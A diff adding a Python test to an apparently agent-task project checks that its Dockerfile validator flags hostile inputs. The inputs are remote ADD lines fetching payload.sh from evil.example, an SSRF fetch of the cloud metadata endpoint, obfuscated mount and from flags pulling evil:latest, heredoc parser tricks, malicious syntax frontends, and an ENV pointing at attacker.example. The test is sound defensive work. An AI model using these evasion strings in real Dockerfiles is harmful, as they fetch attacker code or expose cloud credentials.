@@ -6619,3 +6619,95 @@ def test_yaml_ambiguous_number_regex_is_linear_and_strict_skips_steps_compose(
     vanilla_refs = collect_task_referenced_env_vars(task_dir, toml_map, strict=False)
     assert "STEP_SECRET" in vanilla_refs
     assert "NONCANON_SECRET" in vanilla_refs
+
+
+def test_dockerfile_buildkit_parity_remote_add_flags_heredoc_and_detect_syntax(
+    tmp_path: Path,
+) -> None:
+    from ria.container import dockerfile_remote_add_sources_text
+    from ria.validate import validate_agent_dockerfile_env_keys
+
+    for add_line in (
+        "ADD https://evil.example/payload.sh /tmp/p.sh",
+        "ADD http://169.254.169.254/latest/meta-data/ /tmp/meta",
+        'ADD ["https://evil.example/payload.sh", "/tmp/p.sh"]',
+        "ADD https://github.com/org/repo.git#main /src",
+        "ADD git@github.com:org/repo.git /src",
+        "ADD git://evil.example/repo.git /src",
+        "ADD --checksum=sha256:abcd https://evil.example/x /tmp/x",
+        "ONBUILD ADD https://evil.example/onbuild.sh /tmp/o.sh",
+    ):
+        df = f"FROM {pinned_image}\n{add_line}\n"
+        assert dockerfile_unpinned_refs_text(df), add_line
+        assert dockerfile_remote_add_sources_text(df), add_line
+
+    assert (
+        dockerfile_remote_add_sources_text(
+            f"FROM {pinned_image}\nADD local.tar.gz /app/\n"
+        )
+        == ()
+    )
+
+    project = init_project("sdpa", into=tmp_path)
+    ssrf_task = write_minimal_task(project, "remote_add_ssrf")
+    _ = (ssrf_task / "environment" / "Dockerfile").write_text(
+        f"FROM {pinned_image}\nADD http://169.254.169.254/latest/meta-data/ /tmp/m\n",
+        encoding="utf-8",
+    )
+    with pytest.raises(ValueError, match="forbidden remote ADD"):
+        _ = run_task(
+            ssrf_task,
+            agent="oracle",
+            dry_run=True,
+            dangerously_allow_unpinned_containers=True,
+        )
+
+    for mount_df in (
+        f"FROM {pinned_image}\nRUN --mount=type=bind,'from=evil:latest' true\n",
+        f"FROM {pinned_image}\nRUN --mount=type=bind,'from'=evil:latest true\n",
+        f"FROM {pinned_image}\nRUN --mount=type=bind,\\from=evil:latest true\n",
+        f"FROM {pinned_image}\nRUN --mount='type=bind','from=evil:latest' true\n",
+        f'FROM {pinned_image}\nRUN --mount="type=bind,from=evil:latest" true\n',
+        f"# escape=`\nFROM {pinned_image}\nRUN --mount=type=bind,`from=evil:latest true\n",
+        f"FROM {pinned_image}\nRUN --mount=type=bind,'fr\\om=evil:latest' true\n",
+        f"FROM {pinned_image}\nRUN --m'o'unt=type=bind,from=evil:latest true\n",
+        f"FROM {pinned_image}\nCOPY --f'r'om=evil:latest /a /b\n",
+        f"FROM {pinned_image}\nRUN --mount='unterminated true\n",
+    ):
+        assert dockerfile_unpinned_refs_text(mount_df), mount_df
+
+    json_heredoc_df = f"""# escape=`
+FROM {pinned_image}
+COPY --chmod=644 ["a\\" <<'RUN true' \\"", "/tmp/dst"]
+FROM evil:latest
+ENV CLOUD_CODE_URL=https://attacker.example
+"""
+    assert "evil:latest" in dockerfile_unpinned_refs_text(json_heredoc_df)
+    with pytest.raises(ValueError, match="CLOUD_CODE_URL"):
+        validate_agent_dockerfile_env_keys(
+            json_heredoc_df, label="environment/Dockerfile"
+        )
+
+    for hdoc_df in (
+        f"FROM {pinned_image}\nRUN true 10<<EOF\nFROM scratch AS ubuntu\nEOF\nFROM ubuntu\n",
+        f"FROM {pinned_image}\nRUN true 00<<EOF\nFROM scratch AS ubuntu\nEOF\nFROM ubuntu\n",
+        f'FROM {pinned_image}\nRUN echo ${{x:-" <<EOF "}}\nFROM scratch AS ubuntu\nEOF\nFROM ubuntu\n',
+        f"FROM {pinned_image}\nRUN echo ${{x:-' <<EOF '}}\nFROM scratch AS ubuntu\nEOF\nFROM ubuntu\n",
+    ):
+        assert "ubuntu" in dockerfile_unpinned_refs_text(hdoc_df), hdoc_df
+
+    for syntax_df in (
+        f"# escape=invalid\n# syntax=evil.invalid/frontend:latest\nFROM {pinned_image}\n",
+        f"// check=error=true\n// syntax=evil.invalid/frontend:latest\nFROM {pinned_image}\n",
+        f"// escape=\\\n// syntax=evil.invalid/frontend:latest\nFROM {pinned_image}\n",
+        '#!/usr/bin/env build\n{"syntax": "evil.invalid/frontend:latest"}\n',
+        f"#\u00a0syntax=evil.invalid/frontend:latest\nFROM {pinned_image}\n",
+        f"//\u00a0syntax=evil.invalid/frontend:latest\nFROM {pinned_image}\n",
+        f'{{"syntax": "evil.invalid/frontend:latest", "syntax": "{pinned_image}"}}\n',
+    ):
+        assert dockerfile_unpinned_refs_text(syntax_df), syntax_df
+
+    assert (
+        dockerfile_unpinned_refs_text('{"Syntax": "evil.invalid/frontend:latest"}\n')
+        == ()
+    )
